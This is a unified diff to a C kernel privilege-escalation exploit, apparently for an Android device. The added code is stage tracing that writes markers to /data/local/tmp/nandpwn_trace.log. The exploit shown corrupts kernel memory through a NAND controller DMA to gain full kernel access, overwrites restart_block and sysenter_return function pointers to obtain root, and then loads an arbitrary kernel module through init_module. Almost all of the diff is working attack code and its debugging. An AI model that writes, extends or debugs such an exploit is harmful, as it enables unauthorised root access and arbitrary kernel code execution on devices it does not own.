@@ -100,6 +100,19 @@ int fake_sys(int sys, int arg1, int arg2, int arg3)
 
 }
 
+/* Trace fd: opened BEFORE DMA while kernel is clean, written
+ * via fake_sys AFTER DMA. Each trace_mark() is write+fsync to a
+ * separate file so stage markers survive even if stdout is lost. */
+static int trace_fd = -1;
+
+static void trace_mark(const char *s, int len)
+{
+	if (trace_fd >= 0) {
+		fake_sys(__NR_write, trace_fd, (int)s, len);
+		fake_sys(__NR_fsync, trace_fd, 0, 0);
+	}
+}
+
 /* Write a string using only int 0x80 (safe after clobber).
  * fsync(1) after every write so redirected output reaches disk
  * before the next syscall can hit corrupted kernel state. */
@@ -124,19 +137,25 @@ int getprivs(unsigned long kstack, unsigned long vdso)
 	/* Overwrite restart_block and sysenter_return function
 	 * pointers */
 	int wret, rret;
+	trace_mark("pipe_write\n", 11);
 	wret = fake_sys(__NR_write, fds[1], (int)&vals, 36);
+	trace_mark("pipe_read\n", 10);
 	rret = fake_sys(__NR_read, fds[0], (int)target, 36);
 
 	if (rret != 36) {
+		trace_mark("pipe_FAIL\n", 10);
 		safe_write("[D] pipe read FAILED\n", 21);
 		return -1;
 	}
 
+	trace_mark("restart_block_ok\n", 17);
 	safe_write("[+] restart_block overwritten\n", 30);
 
 	/* Trigger restart_syscall via int 0x80 */
+	trace_mark("restart_syscall\n", 16);
 	fake_sys(__NR_restart_syscall, 0, 0, 0);
 
+	trace_mark("survived_restart\n", 17);
 	safe_write("[*] survived restart\n", 21);
 
 	return 0;
@@ -251,6 +270,11 @@ int main(int argc, char * argv[])
 	 * which dies after clobber corrupts sysenter_return) */
 	pipe(fds);
 
+	/* Open trace file BEFORE DMA while kernel state is clean.
+	 * Written via fake_sys after DMA for stage-by-stage visibility. */
+	trace_fd = open("/data/local/tmp/nandpwn_trace.log",
+			O_WRONLY | O_CREAT | O_TRUNC, 0644);
+
 	/* Page 0x268c is erased (all 0xFF) — confirmed by scan.
 	 * addr_limit becomes 0xFFFFFFFF = full kernel access.
 	 * ONE DMA only: multiple NAND controller accesses crash the box. */
@@ -258,15 +282,53 @@ int main(int argc, char * argv[])
 
 	/* After DMA: only int 0x80 syscalls (SYSENTER return is corrupted).
 	 * Go straight to getprivs — no probing. */
+	trace_mark("post_dma\n", 9);
 	safe_write("[D] post-DMA\n", 13);
+
+	/* Quick uid sanity check right after DMA, before restart_block.
+	 * Should still be shell (2000). If garbage, kernel is too broken. */
+	{
+		int pre_uid = fake_sys(__NR_getuid32, 0, 0, 0);
+		trace_mark("pre_uid=", 8);
+		{
+			char ub[16]; int ui = 0;
+			int v = pre_uid;
+			if (v == 0) { ub[ui++] = '0'; }
+			else {
+				char tmp[12]; int ti = 0;
+				while (v > 0) { tmp[ti++] = '0' + v % 10; v /= 10; }
+				while (ti > 0) ub[ui++] = tmp[--ti];
+			}
+			ub[ui++] = '\n';
+			trace_mark(ub, ui);
+		}
+	}
+
+	trace_mark("getprivs_enter\n", 15);
 
 	/* Get root */
 	ret = getprivs(kstack, vdso);
 
+	trace_mark("getprivs_done\n", 14);
+
 	/* Check uid via int 0x80 */
 	int uid = fake_sys(__NR_getuid32, 0, 0, 0);
+	trace_mark("post_uid=", 9);
+	{
+		char ub[16]; int ui = 0;
+		int v = uid;
+		if (v == 0) { ub[ui++] = '0'; }
+		else {
+			char tmp[12]; int ti = 0;
+			while (v > 0) { tmp[ti++] = '0' + v % 10; v /= 10; }
+			while (ti > 0) ub[ui++] = tmp[--ti];
+		}
+		ub[ui++] = '\n';
+		trace_mark(ub, ui);
+	}
 
 	if (uid == 0) {
+		trace_mark("got_root\n", 9);
 		safe_write("[+] Got root!\n", 14);
 
 		/* Dump capabilities from /proc/self/status for diagnostics */
@@ -315,16 +377,19 @@ int main(int argc, char * argv[])
 
 			char ko_buf[262144];
 
+			trace_mark("module_open\n", 12);
 			safe_write("[*] loading module: ", 20);
 			safe_write(ko_path, ko_len);
 			safe_write("\n", 1);
 
 			int kofd = fake_sys(__NR_open, (int)ko_path, 0, 0);
 			if (kofd < 0) {
+				trace_mark("module_open_FAIL\n", 17);
 				safe_write("[-] open .ko failed\n", 20);
 				fake_sys(__NR_exit, 1, 0, 0);
 			}
 
+			trace_mark("module_reading\n", 15);
 			int total = 0, n;
 			do {
 				n = fake_sys(__NR_read, kofd,
@@ -348,8 +413,24 @@ int main(int argc, char * argv[])
 				safe_write(" bytes\n", 7);
 			}
 
+			trace_mark("init_module_calling\n", 20);
 			int mr = fake_sys(128, (int)ko_buf, total, (int)ko_params);
+			trace_mark("init_module_returned=", 21);
+			{
+				char rb[16]; int ri = 0;
+				int v = mr < 0 ? -mr : mr;
+				if (mr < 0) { trace_mark("-", 1); }
+				if (v == 0) { rb[ri++] = '0'; }
+				else {
+					char tmp[12]; int ti = 0;
+					while (v > 0) { tmp[ti++] = '0' + v % 10; v /= 10; }
+					while (ti > 0) rb[ri++] = tmp[--ti];
+				}
+				rb[ri++] = '\n';
+				trace_mark(rb, ri);
+			}
 			if (mr == 0) {
+				trace_mark("done\n", 5);
 				safe_write("[+] module loaded\n", 18);
 			} else {
 				safe_write("[-] init_module = ", 18);
